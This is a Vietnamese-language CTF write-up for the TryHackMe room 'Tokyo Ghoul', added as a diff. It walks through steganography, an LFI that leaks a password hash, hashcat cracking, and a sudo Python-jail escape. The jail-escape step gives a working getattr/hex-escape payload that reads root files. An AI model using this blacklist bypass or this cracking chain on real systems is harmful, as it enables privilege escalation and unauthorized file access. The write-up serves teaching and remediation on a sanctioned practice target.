@@ -1,0 +1,135 @@
+---
+title: 'Tokyo Ghoul'
+description: 'FTP nặc danh dẫn qua passphrase từ một binary được reverse, steganography và một chuỗi morse/hex/base64 tới một thư mục web ẩn có LFI làm lộ hash mật khẩu; crack nó cho SSH, và một Python jail dựa trên blacklist chạy qua sudo bị thoát để đọc root flag.'
+date: 2026-03-01
+platform: tryhackme
+room: 'Tokyo Ghoul'
+roomUrl: 'https://tryhackme.com/room/tokyoghoul666'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'web'
+  - 'lfi'
+  - 'password-cracking'
+  - 'steganography'
+  - 'reverse-engineering'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'arbitrary file read'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Tokyo Ghoul" trên TryHackMe — một cuộc săn tìm theo chủ đề anime. FTP nặc danh trao một binary và một ảnh; reverse binary cho một steghide passphrase, file trích xuất ra là một chuỗi morse→hex→base64 dẫn tới một thư mục web ẩn, một LFI ở đó làm lộ một hash mật khẩu, và một Python jail dựa trên blacklist chạy qua sudo bị thoát để đọc root flag._
+
+> Tokyo Ghoul là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Box này dùng flag dạng giá trị trần; flag và mật khẩu khôi phục được hiển thị dưới dạng `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**FTP** nặc danh chứa `need_to_talk` (một ELF hỏi passphrase) và `rize_and_kaneki.jpg` → reverse binary (Ghidra) để lấy passphrase, chạy nó để có một **steghide** passphrase → `steghide extract` ảnh ra một file **morse code** → giải morse → **hex** → **base64** → tên một thư mục ẩn → thư mục web đó có một **LFI** làm lộ **SHA-512 crypt hash** của `kamishiro` → crack nó (`hashcat -m 1800` + rockyou) → SSH thành **kamishiro** (user flag) → `sudo` cho phép `python3 /home/kamishiro/jail.py`, một Python sandbox blacklist → thoát qua `getattr` + tên thuộc tính mã hoá hex để đọc **/root/root.txt**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+`nmap` cho thấy FTP nặc danh, SSH, và Apache:
+
+```text
+21/tcp open  ftp   vsftpd 3.0.3   # Anonymous FTP login allowed
+22/tcp open  ssh   OpenSSH 7.2p2 Ubuntu
+80/tcp open  http  Apache 2.4.18  # "Welcome To Tokyo goul"
+```
+
+Thư mục `need_Help?/Talk_with_me/` của FTP nặc danh chứa một binary (`need_to_talk`) và một ảnh (`rize_and_kaneki.jpg`).
+
+### **Lỗ hổng**
+
+Phần lớn box là một chuỗi manh mối CTF (reverse engineering → steganography → câu đố mã hoá). Hai lỗi _bảo mật_ thực sự là một **LFI** web đọc file tuỳ ý (làm lộ hash mật khẩu) và một **Python “jail” chạy qua sudo** mà bảo vệ là một blacklist từ khoá.
+
+<Callout type="insight">
+
+Privesc là phần đáng học: `jail.py` chạy `exec(input)` nhưng trước đó từ chối bất kỳ input nào chứa các chuỗi con `eval`, `exec`, `import`, `open`, `os`, `read`, `system`, `write`. Một blacklist chuỗi con dễ dàng bị bypass — tiếp cận cùng các hàm đó qua `getattr(...)` và viết tên method bằng **escape hex** (`'\x6f\x70\x65\x6e'` là `open`). Blacklist không bao giờ thấy các từ bị cấm, nên sandbox chẳng phải sandbox.
+
+</Callout>
+
+### **Bước 1 — reverse binary → steghide → giải chuỗi**
+
+```text
+# Ghidra on need_to_talk -> hardcoded passphrase; run it:
+./need_to_talk   # enter passphrase -> prints a steghide passphrase
+steghide extract -sf rize_and_kaneki.jpg   # passphrase from the binary -> yougotme.txt (morse)
+```
+
+Giải morse thành hex, rồi hex thành base64, rồi base64 thành text — kết quả là tên một thư mục ẩn:
+
+```text
+# morse -> 5A44...3D3D (hex) -> base64 -> "d1r3c70ry_center"
+```
+
+### **Bước 2 — LFI làm lộ hash mật khẩu → crack → SSH (user flag)**
+
+`gobuster` trên `/d1r3c70ry_center/` tìm `/claim`, có một **local file inclusion**. Đọc dữ liệu kiểu `/etc/passwd` để khôi phục SHA-512 crypt hash của `kamishiro`, rồi crack:
+
+```text
+# LFI -> kamishiro:$6$...  (SHA-512 crypt)
+hashcat -m 1800 -a 0 kamishiro_hash.txt rockyou.txt   # -> <redacted>
+ssh kamishiro@$IP
+kamishiro@vagrant:~$ cat user.txt   # <redacted>
+```
+
+### **Bước 3 — thoát Python jail chạy qua sudo → root flag**
+
+```text
+kamishiro@vagrant:~$ sudo -l
+# (ALL) /usr/bin/python3 /home/kamishiro/jail.py
+```
+
+`jail.py` chạy `exec(input)` sau một blacklist từ khoá. Bypass bằng cách đi qua `__builtins__` với `getattr` và tên method mã hoá hex để không từ cấm nào xuất hiện:
+
+```text
+sudo /usr/bin/python3 /home/kamishiro/jail.py
+>>> print(getattr(getattr(getattr(main,'__globals__')['__builtins__'],'\x6f\x70\x65\x6e')('/root/root.txt','rb'),'\x72\x65\x61\x64')())
+# -> b'<redacted>'
+```
+
+Cách này đọc flag thuộc root qua interpreter chạy bằng sudo. Cùng primitive (`open`+`read`, hoặc sinh một shell) đọc bất kỳ file root nào — trên thực tế là xâm phạm root hoàn toàn.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 \~8.1** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N`). Một LFI web làm lộ một hash mật khẩu mà một mật khẩu yếu khiến nó crack được, cho truy cập SSH đã xác thực. Một script Python chạy qua `sudo` mà `exec` input người dùng sau một blacklist từ khoá bị thoát dễ dàng, cho phép đọc file tuỳ ý (và thực thi mã) dưới quyền root — trên thực tế là xâm phạm root hoàn toàn.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Sửa LFI:** không bao giờ dựng đường dẫn file từ input người dùng; dùng allow-list các file có thể include và resolve/prefix-check đường dẫn.
+- **Ép mật khẩu mạnh** và lưu bằng hash chậm có salt; mật khẩu kiểu `password` gục trước rockyou tức thì.
+- **Không bao giờ** **`exec`\*\***/\***\*`eval`** **input người dùng.** Một blacklist từ khoá không phải sandbox; nếu phải chạy code người dùng, cô lập nó (subprocess, seccomp, không builtins) — và đừng chạy qua `sudo`.
+- **Không phơi bày binary/ảnh có bí mật nhúng** trên FTP nặc danh.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Lần theo chuỗi, nhưng biết lỗi thật.** Câu đố anime là gia vị; LFI và jail là lỗ hổng.
+- **Mã hoá không phải mật mã.** morse→hex→base64 chỉ là obfuscation.
+- **Blacklist thua** **`getattr`** **+ escape hex.** Python sandbox dựa trên chuỗi con bị cấm là một escape kinh điển.
+- **`sudo`** **trên một interpreter là root.** Bất kỳ `python3 script.py` nào bạn tác động được là một đường lên root.
+
+Tokyo Ghoul bọc các kỹ thuật thật — RE, stego, LFI, Python jailbreak — trong một cuộc săn tìm theo chủ đề. Cảm ơn đã đọc.
